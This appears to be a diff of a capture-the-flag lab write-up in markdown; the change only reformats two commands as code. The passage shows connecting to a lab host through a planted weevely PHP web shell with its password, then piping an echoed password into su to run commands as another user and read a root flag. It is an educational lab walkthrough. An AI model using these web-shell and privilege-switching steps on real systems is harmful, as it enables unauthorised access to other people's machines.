@@ -48,8 +48,8 @@
   * `weevely http://10.0.5.32/phpmyadmin/ring.php sec335`
 * Once I was in I did some research on how to run commands as another user as simply switching to the gollum user was not working. I ended up running the following commands and was able to run commands as gollum
   * echo 1234 >> pass.txt
-  * echo `cat pass.txt` | su - gollum -c "whoami"
-  * echo `cat pass` | su - gollum -c "cat root-flag.txt"
+  * ```echo `cat pass.txt` | su - gollum -c "whoami"```
+  * ```echo `cat pass` | su - gollum -c "cat root-flag.txt"```
 * With these commands I was able to find I was indeed root and I could access the root flag. 
 * The main thing to consider here is that the password needs to be echoed in before running su so that the password doesn't try to prompt. If the password does attempt to prompt it will just say authentication failure every time since you are not in an actual shell and rather a web shell.
 ![](https://i.imgur.com/eqrFUrF.png)
